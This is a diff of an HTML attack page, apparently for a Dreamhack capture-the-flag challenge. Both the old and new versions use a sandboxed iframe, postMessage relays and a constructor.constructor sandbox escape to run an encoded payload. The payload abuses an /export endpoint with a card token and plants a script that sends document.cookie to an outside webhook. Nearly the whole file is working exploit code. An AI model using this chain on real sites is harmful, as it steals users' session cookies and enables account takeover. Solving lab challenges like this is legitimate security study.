@@ -1,41 +1,24 @@
 <!DOCTYPE html>
 <html>
 <body>
-<script>
-var HOST = "http://host3.dreamhack.games:18381";
-var WEBHOOK = "https://bslqgtt.request.dreamhack.games";
-
-// widget name 받으면 /review로 이동
-window.addEventListener('message', function(e) {
-  var d = e.data;
-  if (typeof d === 'string' && d.endsWith('.js')) {
-    location.href = HOST + '/review?widget=' + d;
-  }
-});
-
-// preview 안에서 실행할 코드: export 후 widget name을 opener→parent로 전달
-var innerJS = 'fetch("/export",{method:"POST",headers:{"X-Card-Token":window.CARD_TOKEN,"Content-Type":"application/javascript"},body:\'fetch("' + WEBHOOK + '?c="+document.cookie)\'}).then(function(r){return r.text()}).then(function(n){opener.postMessage(n,"*")})';
-
-// percent-encode
-var enc = '';
-for (var i = 0; i < innerJS.length; i++) {
-  enc += '%' + ('0' + innerJS.charCodeAt(i).toString(16)).slice(-2);
+<iframe sandbox="allow-scripts allow-popups allow-popups-to-escape-sandbox" srcdoc="<script>
+var WEBHOOK='https://bslqgtt.request.dreamhack.games';
+var w=window.open('http://localhost:5000/preview');
+window.addEventListener('message',function(e){
+var d=String(e.data).trim();
+if(d.indexOf('.js')>-1){
+w.location='http://localhost:5000/review?widget='+d;
+}else{
+new Image().src=WEBHOOK+'?debug='+encodeURIComponent(d);
 }
-
-var formula = '""[unescape(\'%63onstructor\')][unescape(\'%63onstructor\')](unescape(\'' + enc + '\'))()';
-
-// sandboxed iframe: null origin으로 preview에 postMessage
-// preview에서 온 widget name은 parent(공격페이지)로 relay
-var srcdoc = '<scr' + 'ipt>' +
-  'window.addEventListener("message",function(e){if(typeof e.data==="string"&&e.data.endsWith(".js")){parent.postMessage(e.data,"*")}});' +
-  'var w=window.open("' + HOST + '/preview","prev");' +
-  'setTimeout(function(){w.postMessage(' + JSON.stringify(formula) + ',"*")},2000);' +
-  '</scr' + 'ipt>';
-
-var s = document.createElement('iframe');
-s.sandbox = 'allow-scripts allow-popups allow-popups-to-escape-sandbox';
-s.srcdoc = srcdoc;
-document.body.appendChild(s);
-</script>
+});
+var innerJS='fetch(\"/export\",{method:\"POST\",headers:{\"X-Card-Token\":window.CARD_TOKEN,\"Content-Type\":\"application/javascript\"},body:\"fetch(\\\"'+WEBHOOK+'?c=\\\"+document.cookie)\"}).then(function(r){return r.text()}).then(function(n){opener.postMessage(n,\\\"*\\\")})';
+var enc='';
+for(var i=0;i<innerJS.length;i++){enc+='%'+('0'+innerJS.charCodeAt(i).toString(16)).slice(-2);}
+var formula='[][\"con\"+\"structor\"][\"con\"+\"structor\"](unescape(\"'+enc+'\"))()';
+setTimeout(function(){
+w.postMessage(formula,'*');
+},3000);
+</script>"></iframe>
 </body>
 </html>
